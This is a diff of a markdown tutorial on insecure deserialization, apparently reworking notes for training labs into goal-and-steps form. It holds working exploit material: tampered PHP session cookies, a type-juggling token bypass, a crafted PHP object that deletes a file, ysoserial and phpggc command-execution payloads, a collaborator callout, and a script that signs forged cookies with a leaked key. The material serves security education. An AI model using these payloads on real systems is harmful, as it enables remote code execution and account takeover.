@@ -4,7 +4,21 @@
 
 > **In plain words:** Rebuilding an object from untrusted data can run hidden code.
 
-**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [Recognize it](#recognize-it) · [Key terms](#key-terms) · [Lab techniques](#lab-techniques) · [Mitigation](#mitigation)
+You pack a suitcase, send it, and someone unpacks it at the other end. Serialization is packing. Now imagine that the person unpacking follows every instruction they find inside. Let's pack something interesting.
+
+**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [Recognize it](#recognize-it) · [Key terms](#key-terms) · [Labs](#labs) · [Mitigation](#mitigation)
+
+<details>
+<summary><b>Jump to a lab (6)</b></summary>
+
+1. [Change an object](#lab-change-an-object)
+2. [Change a data type](#lab-change-a-data-type)
+3. [Use an existing feature](#lab-use-an-existing-feature)
+4. [Inject an object in PHP](#lab-inject-an-object-in-php)
+5. [Java with Apache Commons](#lab-java-with-apache-commons)
+6. [PHP with a ready-made chain](#lab-php-with-a-ready-made-chain)
+
+</details>
 
 ## What it is
 
@@ -49,76 +63,116 @@ O:4:"User":2:{s:4:"name";s:6:"carlos";s:10:"isLoggedIn";b:1;}
 
 A chain in a popular library, such as Apache Commons Collections, may work on any site that uses it.
 
-## Lab techniques
+## Labs
 
-### 1. Change an object
+### Lab: Change an object
 
-Decode the session cookie, change the value, encode it again and send it.
+**Goal:** Become an admin and delete `carlos`.
 
-### 2. Change a data type
+**Method:** The session cookie is a PHP object with an `admin` value.
 
-In PHP 7 and earlier, `0 == "Example string"` is true.
+**Steps**
 
-1. Change the username to `administrator` and its length to 13.
-2. Replace the access token with the number zero:
+1. Log in and decode the cookie from URL and Base64.
+2. Find `s:5:"admin";b:0;` and change it to `b:1`.
+3. Encode it again and use it as your cookie.
+4. Open `/admin` and delete `carlos`.
+
+### Lab: Change a data type
+
+**Goal:** Become the administrator.
+
+**Method:** In PHP 7 and earlier, `0 == "Example string"` is true. So the number zero "matches" the secret token.
+
+**Steps**
+
+1. Decode the cookie.
+2. Change the username to `administrator` and its length to 13.
+3. Replace the access token with the number zero:
 
 ```text
 s:12:"access_token";i:0;
 ```
 
-### 3. Use an existing feature
+4. Encode it, use it as your cookie, open `/admin` and delete `carlos`.
 
-Deleting an account also deletes the avatar file listed in the cookie.
+### Lab: Use an existing feature
 
-1. Send the delete request to Repeater.
-2. Change the path to `/home/carlos/morale.txt` and its length to 23.
-3. Send it. The file is deleted with the account.
+**Goal:** Delete `/home/carlos/morale.txt`.
 
-### 4. Inject an object in PHP
+**Method:** Deleting an account also deletes the avatar file named in the cookie. You choose the file.
 
-1. Add `~` to a file name to read a backup copy: `/libs/CustomTemplate.php~`
-2. The class deletes the file at `lock_file_path`.
-3. Replace the cookie with this object, encoded:
+**Steps**
+
+1. Send the delete-account request to Repeater.
+2. In the cookie, change `avatar_link` to `/home/carlos/morale.txt` and its length to 23.
+3. Send it. The file disappears together with your account.
+
+### Lab: Inject an object in PHP
+
+**Goal:** Delete `/home/carlos/morale.txt`.
+
+**Method:** A class in the source code deletes a file when its object is destroyed. Send such an object.
+
+**Steps**
+
+1. The page source mentions `/libs/CustomTemplate.php`. Add `~` to read a backup copy: `/libs/CustomTemplate.php~`
+2. Find `__destruct()`. It deletes the file at `lock_file_path`.
+3. Encode this object with Base64 and URL encoding, and use it as your cookie:
 
 ```text
 O:14:"CustomTemplate":1:{s:14:"lock_file_path";s:23:"/home/carlos/morale.txt";}
 ```
 
-### 5. Java with Apache Commons
+4. Send any request. The file is deleted.
 
-**ysoserial** builds ready-made Java payloads.
+### Lab: Java with Apache Commons
 
-1. Check the data for `aced 0005`:
+**Goal:** Delete `/home/carlos/morale.txt`.
+
+**Method:** The library already contains a chain of code that runs commands. **ysoserial** builds the object for you.
+
+**Steps**
+
+1. Check the cookie. Java objects start with `aced 0005`:
 
 ```bash
 echo "DATA_TO_CHECK" | base64 -d | xxd | head
 ```
 
-2. Create a payload that contacts your server:
+2. Create the payload:
 
 ```bash
-java -jar ysoserial.jar CommonsCollections4 "ping YOUR-COLLABORATOR" | base64 -w 0
+java -jar ysoserial.jar CommonsCollections4 "rm /home/carlos/morale.txt" | base64 -w 0
 ```
 
-3. URL-encode the result, put it in the cookie and send it.
-4. A request in Collaborator shows that the chain works.
+3. URL-encode the result, use it as the cookie and send it.
 
-Two other useful payloads:
+**Notes**
 
-- `URLDNS` confirms deserialization with a DNS lookup.
+- To test safely first, use a command such as `ping YOUR-COLLABORATOR`.
+- Java 16 and later need extra `--add-opens` options, which the tool's page lists.
+- `URLDNS` confirms deserialization with a DNS lookup only.
 - `JRMPClient` makes the server open a TCP connection to an IP address.
 
-### 6. PHP with a ready-made chain
+### Lab: PHP with a ready-made chain
 
-1. Decode the cookie. It is a signed PHP object.
-2. Find the secret key on the debug page under `/cgi-bin`.
-3. Create the object with **phpggc**:
+**Goal:** Delete `/home/carlos/morale.txt`.
+
+**Method:** The cookie is signed, but the key leaks. **phpggc** builds the object and you sign it.
+
+**Steps**
+
+1. Decode the cookie. It contains an object and a signature.
+2. An error shows that the site uses Symfony 4.3.6.
+3. Find the secret key on the debug page under `/cgi-bin`.
+4. Create the object:
 
 ```bash
 ./phpggc Symfony/RCE4 exec 'rm /home/carlos/morale.txt' | base64 -w 0
 ```
 
-4. Sign it with the secret key:
+5. Sign it with this script:
 
 ```php
 <?php
@@ -128,7 +182,7 @@ $cookie = urlencode('{"token":"' . $object . '","sig_hmac_sha1":"' . hash_hmac('
 echo $cookie;
 ```
 
-5. Use the output as the session cookie.
+6. Use the output as your session cookie and send a request.
 
 ## Mitigation
 
